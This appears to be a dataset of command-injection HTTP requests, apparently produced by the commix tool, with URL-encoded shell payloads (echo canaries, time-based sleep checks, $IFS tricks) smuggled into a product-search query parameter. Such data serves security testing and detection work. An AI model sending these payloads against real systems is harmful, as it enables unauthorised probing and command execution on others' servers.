+cmdi,GET,/rest/products/search?q=%26%26echo%20YFZXJX%24%28%2850%2B26%29%29%24%28echo%20YFZXJX%29YFZXJX%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%20%5B%201%20-ne%20%24%28echo%20XOCDUH%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%24IFSQKZBJP%24%28%2823%2B59%29%29%24%28echo%24IFSQKZBJP%29QKZBJP%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=echo%20VDJOCF%24%28%2850%2B82%29%29%24%28echo%20VDJOCF%29VDJOCF%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26%20sleep%200%20%26%26%20str%3D%24%28echo%20DKKEQZ%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%202%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%24IFSGCRBKK%24%28%2837%2B88%29%29%24%28echo%24IFSGCRBKK%29GCRBKK%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20UOMPHD%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%201%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%20%5B%209%20-ne%20%24%28echo%20RLZFDE%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2522%3B%20str%3D%24%28echo%20BBUDLO%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%3B%20str%3D%24%28echo%20VPBZFR%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%207%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26echo%24IFSGQPCYE%24%28%283%2B64%29%29%24%28echo%24IFSGQPCYE%29GQPCYE%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%208%20-ne%20%24%28echo%20MYDVJM%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2522%3B%20str%3D%24%28echo%20USUNJP%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%0Aecho%20LFVTXU%24%28%2870%2B65%29%29%24%28echo%20LFVTXU%29LFVTXU%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%26%20sleep%200%20%26%26%20str%3D%24%28echo%20KMQXRC%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%205%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%29print%28%60echo%20VIVSXO%3Becho%20%24%28%2860%2B28%29%29%3Becho%20VIVSXO%3Becho%20VIVSXO%60%29%3BVIVSXO,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0Aecho%20XKMVBL%24%28%2816%2B26%29%29%24%28echo%20XKMVBL%29XKMVBL,,command-injection-commix.txt
